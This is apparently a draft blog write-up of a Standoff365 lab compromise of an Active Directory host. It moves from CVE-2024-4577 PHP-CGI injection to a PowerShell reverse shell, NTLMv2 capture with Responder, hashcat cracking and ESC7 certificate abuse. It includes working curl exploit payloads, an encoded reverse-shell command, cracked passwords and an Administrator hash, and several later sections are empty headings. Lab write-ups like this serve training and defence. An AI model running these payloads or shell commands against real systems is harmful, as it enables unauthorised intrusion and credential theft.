@@ -1,0 +1,264 @@
++++
+date = '2026-12-23T16:26:33+01:00'
+draft = true
+title = 'Standoff365 Carbon IT Company'
++++
+
+# Carbon IT Company
+
+## Executive Summary
+
+**CARBON** (`carbon.standalone.stf` / `carbon.standoff.stf`, `10.124.249.4`) is a Windows Server 2022 (Build 20348) Active Directory and Certificate Services host in the `standoff.stf` domain that demonstrates a realistic multi-stage compromise chain—moving from a misconfigured web stack to credential harvesting, DPAPI-backed secret recovery, AD CS **ESC7** privilege escalation, and AV/EDR-evasive post-exploitation.
+
+Across sessions between July 11 and July 18, 2026, full administrative access was achieved by chaining four primary weaknesses:
+
+* **Unpatched Web Stack (Initial Access):** An exposed XAMPP 8.1.25 instance on TCP 8888 was vulnerable to **CVE-2024-4577**, enabling unauthenticated command execution (`rce.flag`) and a PowerShell reverse shell running as `standoff\httpd`.
+
+
+* **Coerced Auth & Password Reuse:** Triggering outbound authentication to Responder yielded an NTLMv2 hash for `httpd` that cracked rapidly to `RMysteriol`. Password spraying confirmed reuse on `marat.kiselev` account, opening interactive Windows SSH access on port 22.
+
+
+* **Exposed PowerShell Secret & ESC7 Abuse:** `C:\Users\marat.kiselev\Documents\creds_for_scripts.xml` contained DPAPI-protected credentials for `emma.shutova@standoff.stf` (`89-news-MOSCOW-wire-13`), recoverable in-context via `Import-Clixml`. Enumeration of the `standoff-CARBON-CA-2` CA revealed overly permissive **ESC7** rights (`ManageCa` and `ManageCertificates`) for Emma Shutova. Manipulating CA/template state, submitting a `SubCA` request for `Administrator` (Request ID 89), force-issuing it, and authenticating with the PFX yielded the Administrator NT hash (`2025795511c87497c788b762fe6321ac`).
+
+
+* **Defense Friction & WinRM Execution:** Conventional lateral execution paths (`psexec`, `smbexec`, `nxc wmi`, and `wmiexec`) either failed with cleanup/missing-artifact errors, access denials, or hangs consistent with AV/EDR or network inspection interference. Pass-the-hash over **Evil-WinRM** (TCP 5985) succeeded cleanly, allowing retrieval of `lpe.flag` and `ue.flag`.
+
+
+
+---
+
+### Attack Chain at a Glance
+
+| Phase | Vector / Artifact | Outcome |
+| --- | --- | --- |
+| Initial Access | XAMPP 8.1.25 (CVE-2024-4577) on `:8888`| RCE (`rce.flag`) + shell as `standoff\httpd`|
+| Credential Access | Responder NTLMv2 capture + Hashcat |Cracked `RMysteriol`; sprayed to `marat.kiselev`|
+| Lateral Movement | OpenSSH (`:22`) + `creds_for_scripts.xml` | Recovered `emma.shutova` credentials via `Import-Clixml`|
+| Privilege Escalation | AD CS ESC7 on `standoff-CARBON-CA-2` | Issued `Administrator` cert; extracted NT hash|
+| Execution & Impact | Evil-WinRM (`:5985`) pass-the-hash | Bypassed SMB/WMI blocks; read `lpe.flag` & `ue.flag`|
+
+### Key Remediation Takeaways
+
+* **Patch & isolate dev stacks:** Retire or firewall XAMPP/PHP runtimes from reachable ports and patch CVE-2024-4577.
+
+
+* **Eliminate shared passwords & file-stored secrets:** Enforce unique credentials across service/user accounts and avoid storing reusable credentials in user `Documents` folders.
+
+
+* **Harden AD CS ACLs & monitoring:** Audit `ManageCa`/`ManageCertificates` assignments, restrict `SubCA` publishing/issuance, and alert on CA officer changes and forced approvals.
+
+
+## Recon
+
+An `nmap` scan of the target revealed the following listening services.
+
+```
+PORT      STATE SERVICE       VERSION
+22/tcp    open  ssh           OpenSSH for_Windows_8.1 (protocol 2.0)
+| ssh-hostkey: 
+|   3072 92:ea:2c:d8:58:a4:9a:d0:ce:cc:b6:38:64:fd:7b:81 (RSA)
+|   256 8c:ac:63:b9:69:e8:c9:cb:12:3f:f2:b7:7e:a0:55:b4 (ECDSA)
+|_  256 90:d3:44:07:68:96:9c:44:92:26:9b:52:d1:fe:fd:89 (ED25519)
+53/tcp    open  domain        Simple DNS Plus
+88/tcp    open  kerberos-sec  Microsoft Windows Kerberos (server time: 2026-07-11 04:10:35Z)
+135/tcp   open  msrpc         Microsoft Windows RPC
+139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+389/tcp   open  ldap          Microsoft Windows Active Directory LDAP (Domain: standoff.stf0., Site: Default-First-Site-Name)
+| ssl-cert: Subject: commonName=carbon.standoff.stf
+| Subject Alternative Name: othername: 1.3.6.1.4.1.311.25.1:<unsupported>, DNS:carbon.standoff.stf
+| Issuer: commonName=standoff-CARBON-CA-2
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-06-16T03:02:54
+| Not valid after:  2027-06-16T03:02:54
+| MD5:   387f:ff83:8792:56ed:8ded:77c3:b9be:3e93
+|_SHA-1: 6da3:8d2a:2c0c:3fc1:c5a6:2d4e:98c1:9584:771f:165b
+|_ssl-date: TLS randomness does not represent time
+445/tcp   open  microsoft-ds?
+464/tcp   open  kpasswd5?
+593/tcp   open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+636/tcp   open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: standoff.stf0., Site: Default-First-Site-Name)
+| ssl-cert: Subject: commonName=carbon.standoff.stf
+| Subject Alternative Name: othername: 1.3.6.1.4.1.311.25.1:<unsupported>, DNS:carbon.standoff.stf
+| Issuer: commonName=standoff-CARBON-CA-2
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-06-16T03:02:54
+| Not valid after:  2027-06-16T03:02:54
+| MD5:   387f:ff83:8792:56ed:8ded:77c3:b9be:3e93
+|_SHA-1: 6da3:8d2a:2c0c:3fc1:c5a6:2d4e:98c1:9584:771f:165b
+|_ssl-date: TLS randomness does not represent time
+3268/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: standoff.stf0., Site: Default-First-Site-Name)
+|_ssl-date: TLS randomness does not represent time
+| ssl-cert: Subject: commonName=carbon.standoff.stf
+| Subject Alternative Name: othername: 1.3.6.1.4.1.311.25.1:<unsupported>, DNS:carbon.standoff.stf
+| Issuer: commonName=standoff-CARBON-CA-2
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-06-16T03:02:54
+| Not valid after:  2027-06-16T03:02:54
+| MD5:   387f:ff83:8792:56ed:8ded:77c3:b9be:3e93
+|_SHA-1: 6da3:8d2a:2c0c:3fc1:c5a6:2d4e:98c1:9584:771f:165b
+3269/tcp  open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: standoff.stf0., Site: Default-First-Site-Name)
+| ssl-cert: Subject: commonName=carbon.standoff.stf
+| Subject Alternative Name: othername: 1.3.6.1.4.1.311.25.1:<unsupported>, DNS:carbon.standoff.stf
+| Issuer: commonName=standoff-CARBON-CA-2
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-06-16T03:02:54
+| Not valid after:  2027-06-16T03:02:54
+| MD5:   387f:ff83:8792:56ed:8ded:77c3:b9be:3e93
+|_SHA-1: 6da3:8d2a:2c0c:3fc1:c5a6:2d4e:98c1:9584:771f:165b
+|_ssl-date: TLS randomness does not represent time
+3389/tcp  open  ms-wbt-server Microsoft Terminal Services
+| rdp-ntlm-info: 
+|   Target_Name: STANDOFF
+|   NetBIOS_Domain_Name: STANDOFF
+|   NetBIOS_Computer_Name: CARBON
+|   DNS_Domain_Name: standoff.stf
+|   DNS_Computer_Name: carbon.standoff.stf
+|   DNS_Tree_Name: standoff.stf
+|   Product_Version: 10.0.20348
+|_  System_Time: 2026-07-11T04:11:38+00:00
+|_ssl-date: 2026-07-11T04:11:47+00:00; -2s from scanner time.
+| ssl-cert: Subject: commonName=carbon.standoff.stf
+| Issuer: commonName=carbon.standoff.stf
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-06-14T21:52:45
+| Not valid after:  2026-12-14T21:52:45
+| MD5:   9e9a:3bb8:ecda:42eb:d550:b119:4e52:7c32
+|_SHA-1: 9b2a:db90:9d20:6f28:8b44:becb:2db2:5fd8:b497:51f6
+5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+8888/tcp  open  http          Apache httpd 2.4.58 ((Win64) OpenSSL/3.1.3)
+|_http-favicon: Unknown favicon MD5: 6EB4A43CB64C97F76562AF703893C8FD
+| http-methods: 
+|_  Supported Methods: GET HEAD POST OPTIONS
+| http-title: Welcome to XAMPP
+|_Requested resource was http://carbon.standalone.stf:8888/dashboard/
+|_http-server-header: Apache/2.4.58 (Win64) OpenSSL/3.1.3
+9389/tcp  open  mc-nmf        .NET Message Framing
+47001/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+49654/tcp open  msrpc         Microsoft Windows RPC
+49664/tcp open  msrpc         Microsoft Windows RPC
+49665/tcp open  msrpc         Microsoft Windows RPC
+49666/tcp open  msrpc         Microsoft Windows RPC
+49667/tcp open  msrpc         Microsoft Windows RPC
+49668/tcp open  msrpc         Microsoft Windows RPC
+49670/tcp open  msrpc         Microsoft Windows RPC
+49671/tcp open  msrpc         Microsoft Windows RPC
+49672/tcp open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+49675/tcp open  msrpc         Microsoft Windows RPC
+51681/tcp open  msrpc         Microsoft Windows RPC
+56585/tcp open  msrpc         Microsoft Windows RPC
+63951/tcp open  msrpc         Microsoft Windows RPC
+63974/tcp open  msrpc         Microsoft Windows RPC
+Service Info: Host: CARBON; OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-security-mode: 
+|   3:1:1: 
+|_    Message signing enabled and required
+| smb2-time: 
+|   date: 2026-07-11T04:11:36
+|_  start_date: N/A
+|_clock-skew: mean: -2s, deviation: 0s, median: -2s
+
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Sat Jul 11 05:11:54 2026 -- 1 IP address (1 host up) scanned in 87.88 seconds
+```
+
+## XAMPP and CVE-2024-4577
+
+- Port 8888 hosted a XAMPP web server.
+- And nmap in the previous scan further identified the path `/dashboard` on this server.
+
+![XAMPP Server](./01.png)
+
+- The version of XAMPP was 8.1.25, and a quick vulnerability search shows that it is vulnerable
+to **CVE-2024-4577**. This is a critical PHP-CGI argument injection on Windows that lets attackers
+leak script source code or execute arbitrary code remotely.
+- This vulnerability lets us pass input via the request body to the PHP interpreter and execute
+arbitrary code on the target.
+- A simple script payload performing an arithmetic sum was first tested to validate the presence
+of the vulnerability.
+
+```
+curl -XPOST -d '<?php echo 1+1;?>' 'http://carbon.standalone.stf:8888/?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input' -x http://localhost:8080
+```
+- We achieved the expected output of `2`, suggesting the RCE is present.
+
+![Testing CVE-2024-4577](./02.png)
+
+- In BurpSuite, the request captured from the curl command was as follows:
+
+![Payload in burp](./03.png)
+
+- Using the vulnerability, we can get the first flag from the machine `rce.flag`.
+
+```
+curl -XPOST -d "<?php system('type C:\\\\rce.flag 2>&1');?>" 'http://carbon.standalone.stf:8888/?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input' -x http://localhost:8080
+ff985fdb-ead2-4d94-93f4-643f208d8ab6
+```
+
+### Obtain a Reverse Shell
+
+- A powershell reverse shell one-liner was generated with `msfvenom`, and embedded in the request payload.
+- The reverse shell will connect back to a netcat listener on our attack machine and grant use command line access on the target.
+
+```
+curl -XPOST -d "<?php system('powershell.exe -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcgBdADoAOgBTAGkAegBlACAALQ.....MAKQA7AA==');?>" 'http://carbon.standalone.stf:8888/?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input' -x http://localhost:8080
+```
+
+![Reverse shell obtained on target](./04.png)
+
+
+## Initiating outbound-authentication and collect credentials
+
+- With our attacker machine at `10.127.199.182`, we start the tool `responder` on it,
+
+```
+sudo responder -I tun0
+```
+
+- Then initiate an outbound SMB connection from the reverse shell we currently have on the target, towards a path on our attacker machine.
+
+```
+dir \\10.127.199.182\anything_here
+```
+
+- The point is to trigger an authentication as the current user of our reverse shell against our `responder`
+server, and capture its NTMLv2 hash.
+
+![NTLMv2 hash captured via responder](./05.png)
+
+- The NTLMv2-SSP hash is then stored into a file, and cracked with the tool `hashcat` using the `rockyou.txt` dictionary, located in parrot OS at `/usr/share/wordlist/rockyou.txt`.
+
+```
+hashcat -m 5600 -a3 ./hash.txt ./rockyou.txt
+```
+
+![Cracked NTLMv2 hash](./06.png)
+
+
+## User enumeration
+
+## SSH Access
+
+## Recon in AD domain
+
+## Exploiting ESC7 AD CS.
+
+## Obtain remote access
+
+## Ref
